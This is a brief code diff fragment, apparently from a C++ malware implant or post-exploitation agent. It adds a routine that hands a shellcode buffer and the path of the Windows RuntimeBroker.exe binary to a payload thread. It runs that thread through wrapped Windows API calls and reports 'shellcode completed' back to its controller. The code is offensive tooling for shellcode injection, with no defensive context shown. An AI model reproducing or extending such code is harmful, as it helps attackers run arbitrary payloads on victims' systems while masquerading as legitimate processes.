@@ -1,0 +1,14 @@
+ MyWString path = L"C:\\Windows\\System32\\RuntimeBroker.exe";
+        ThreadConfig* tcfg = new ThreadConfig();
+        tcfg->shellcode = &shellcode;
+        tcfg->targetPath = &path;
+        HANDLE h = MyCreateThread(nullptr, 0, PayloadThread, tcfg, 0, nullptr);
+        if(h){
+            MyWaitForSingleObject(h,INFINITE);
+            MyCloseHandle(h);
+            delete tcfg;
+            
+        }
+        ReportResult(cfg, MyString("shellcode completed"));
+        return true;
+    }
